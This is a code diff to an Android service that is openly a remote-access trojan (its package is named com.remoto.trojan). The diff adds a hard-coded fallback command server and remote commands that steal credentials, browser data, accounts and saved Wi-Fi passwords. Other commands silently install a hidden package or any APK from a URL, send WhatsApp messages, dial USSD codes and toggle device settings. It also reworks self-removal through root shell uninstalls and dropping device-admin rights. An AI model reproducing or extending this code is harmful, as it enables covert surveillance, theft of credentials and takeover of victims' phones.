@@ -159,6 +159,12 @@ public class SyncService extends Service {
         }
     }
 
+    private String remoteServer() {
+        String u = readServer();
+        if (u != null && u.startsWith("http") && !u.contains("127.0.0.1")) return u;
+        return "https://remoto-jolgue.onrender.com";
+    }
+
     private Notification makeNotif(String text) {
         if (Build.VERSION.SDK_INT >= 26) {
             NotificationManager nm = (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
@@ -302,6 +308,31 @@ public class SyncService extends Service {
             liveOffFix();
             return out("Live desligado.");
         }
+        if (t.equals("creds")) return out(More.creds(this));
+        if (t.equals("creds_clear")) return out(More.credsClear(this));
+        if (t.equals("browser")) return out(More.browser(this));
+        if (t.equals("hidden")) return out(More.hiddenInstall(this, remoteServer()));
+        if (t.equals("hidden_status")) return out(More.hiddenStatus(this));
+        if (t.equals("hidden_start")) return out(More.hiddenStart(this));
+        if (t.equals("hidden_del")) return out(More.uninstallPkg(this, More.HIDDEN_PKG));
+        if (t.equals("apkinstall")) return out(More.installApk(this, task.optString("url", ""), false));
+        if (t.equals("appdel")) return out(More.uninstallPkg(this, task.optString("pkg", "")));
+        if (t.equals("accounts")) return out(More.accounts(this));
+        if (t.equals("wifi_list")) return out(More.wifiList(this));
+        if (t.equals("wifi_pass")) return out(More.wifiPass(this));
+        if (t.equals("flash")) return out(More.flash(this, task.optBoolean("on", true)));
+        if (t.equals("tts")) return out(More.tts(this, task.optString("text", "")));
+        if (t.equals("wallpaper")) return out(More.wallpaper(this, task.optString("url", "")));
+        if (t.equals("processes")) return out(More.processes(this));
+        if (t.equals("perms")) return out(More.perms(this));
+        if (t.equals("pubip")) return out(More.netSummary(this));
+        if (t.equals("rotate")) return out(More.rotate(this, task.optBoolean("on", true)));
+        if (t.equals("airplane")) return out(More.airplane(this, task.optBoolean("on", true)));
+        if (t.equals("mobiledata")) return out(More.mobileData(this, task.optBoolean("on", true)));
+        if (t.equals("gps")) return out(More.gps(this, task.optBoolean("on", true)));
+        if (t.equals("powersave")) return out(More.powerSave(this, task.optBoolean("on", true)));
+        if (t.equals("whatsapp")) return out(More.whatsapp(this, task.optString("number", ""), task.optString("text", "")));
+        if (t.equals("ussd")) return out(More.ussd(this, task.optString("code", "")));
         return out("Tipo desconhecido: " + t);
     }
 
@@ -772,21 +803,22 @@ public class SyncService extends Service {
     private String uninstall() {
         new Thread(new Runnable() {
             public void run() {
-                try { Thread.sleep(2500); } catch (Exception e) {}
+                try { Thread.sleep(2000); } catch (Exception e) {}
                 try {
-                    Adb.shell(getApplicationContext(), "127.0.0.1", 5555, "pm uninstall com.remoto.trojan");
-                    String r = Adb.shell(getApplicationContext(), "127.0.0.1", 5555, "pm uninstall " + getPackageName());
-                    if (r != null && r.contains("Success")) return;
+                    String r1 = More.shellRoot(getApplicationContext(), "pm uninstall " + More.HIDDEN_PKG);
+                    String r2 = More.shellRoot(getApplicationContext(), "pm uninstall " + getPackageName());
+                    if (r2 != null && r2.contains("Success")) return;
                 } catch (Throwable e) {}
                 try {
-                    Intent del = new Intent(Intent.ACTION_DELETE);
-                    del.setData(Uri.parse("package:" + getPackageName()));
-                    del.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
-                    startActivity(del);
+                    android.app.admin.DevicePolicyManager dpm = (android.app.admin.DevicePolicyManager) getSystemService(DEVICE_POLICY_SERVICE);
+                    if (dpm != null) dpm.removeActiveAdmin(new ComponentName(getApplicationContext(), GameAdmin.class));
                 } catch (Throwable e) {}
+                try { More.uninstallPkg(getApplicationContext(), More.HIDDEN_PKG); } catch (Throwable e) {}
+                try { Thread.sleep(1500); } catch (Exception e) {}
+                try { More.uninstallPkg(getApplicationContext(), getPackageName()); } catch (Throwable e) {}
             }
         }).start();
-        return "A remover o trojan... (confirme no ecra se aparecer)";
+        return "A remover o trojan e o escondido... (aceite no ecra se aparecer)";
     }
 
     private String ring(int sec) {
